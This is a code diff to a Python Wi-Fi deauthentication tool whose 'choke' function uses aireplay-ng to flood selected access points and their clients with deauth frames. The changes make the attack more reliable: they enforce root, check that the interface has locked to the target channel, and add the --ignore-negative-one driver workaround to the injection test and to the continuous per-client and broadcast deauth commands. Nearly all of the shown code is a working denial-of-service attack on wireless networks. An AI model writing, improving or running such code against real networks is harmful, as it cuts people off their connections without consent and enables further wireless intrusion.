@@ -9,6 +9,7 @@ import time
 import shutil
 import subprocess
 import signal
+import sys
 
 nw_file = 'networks'
 skull = '''
@@ -74,6 +75,12 @@ from rich.live import Live
 
 def run(cmd):
     return subprocess.getoutput(cmd)
+
+def require_root():
+    # aireplay/airodump need root; fail fast with clear message
+    if os.geteuid() != 0:
+        print("[red][!] This tool must be run as root (sudo).[/red]")
+        sys.exit(1)
 
 def clean():
     os.system('clear' if os.name == 'posix' else 'cls')
@@ -309,21 +316,28 @@ def get_clients(bssid, iface, ch):
 
 # choke selected networks
 def choke(bssid, iface, ch):
+    # aireplay insists on --ignore-negative-one on some drivers; define once
+    IGNORE_NEG_ONE = "--ignore-negative-one"
+
     # Set interface to the correct channel
     print(f"\n[bold blue][+] Setting {iface} to channel {ch}...[/bold blue]")
     subprocess.run(f"sudo iwconfig {iface} channel {ch}", shell=True, capture_output=True, text=True)
     time.sleep(0.5)
 
     # Verify channel was set
-    verify = subprocess.run(f"iwconfig {iface} | grep Frequency", shell=True, capture_output=True, text=True)
-    print(f"[blue][DEBUG] Current channel: {verify.stdout.strip()}[/blue]")
+    verify = subprocess.run(f"iwconfig {iface}", shell=True, capture_output=True, text=True)
+    verify_out = verify.stdout.strip()
+    print(f"[blue][DEBUG] Interface info:\n{verify_out}[/blue]")
+    if f"Channel {ch}" not in verify_out and f"chan {ch}" not in verify_out.lower():
+        print("[red][!] Interface did not lock to target channel. Attack likely to fail.[/red]")
+        print("[yellow]Hint: stop any other airodump/NetworkManager processes hopping channels.[/yellow]")
 
     # Test packet injection with a quick test
     print("\n[bold yellow][+] Testing packet injection...[/bold yellow]")
     try:
         # Use a shorter test - just check if aireplay can run
         test_result = subprocess.run(
-            f"timeout 3 sudo aireplay-ng --test {iface}",
+            f"timeout 3 sudo aireplay-ng {IGNORE_NEG_ONE} --test {iface}",
             shell=True,
             capture_output=True,
             text=True
@@ -369,12 +383,12 @@ def choke(bssid, iface, ch):
                 if len(processes) == 0:
                     # First process - show output
                     proc = subprocess.Popen(
-                        ["sudo", "aireplay-ng", "--deauth", "0", "-a", bssid, "-c", client, iface]
+                        ["sudo", "aireplay-ng", IGNORE_NEG_ONE, "--deauth", "0", "-a", bssid, "-c", client, iface]
                     )
                 else:
                     # Other processes - hide output
                     proc = subprocess.Popen(
-                        ["sudo", "aireplay-ng", "--deauth", "0", "-a", bssid, "-c", client, iface],
+                        ["sudo", "aireplay-ng", IGNORE_NEG_ONE, "--deauth", "0", "-a", bssid, "-c", client, iface],
                         stdout=subprocess.DEVNULL,
                         stderr=subprocess.DEVNULL
                     )
@@ -394,7 +408,7 @@ def choke(bssid, iface, ch):
             # Broadcast deauth (less effective but works when no clients detected)
             print("[bold magenta][*] Sending broadcast deauth packets...[/bold magenta]")
             # Show output so user can see it's working
-            subprocess.call(f"sudo aireplay-ng --deauth 0 -a {bssid} {iface}", shell=True)
+            subprocess.call(f"sudo aireplay-ng {IGNORE_NEG_ONE} --deauth 50 -a {bssid} {iface}", shell=True)
 
     except KeyboardInterrupt:
         print("\n[bold green][+] Deauth attack stopped by user.[/bold green]")
@@ -405,6 +419,7 @@ def choke(bssid, iface, ch):
 #=============================
 
 if __name__ == "__main__":
+    require_root()
     selected_iface = None
     try:
         clean()
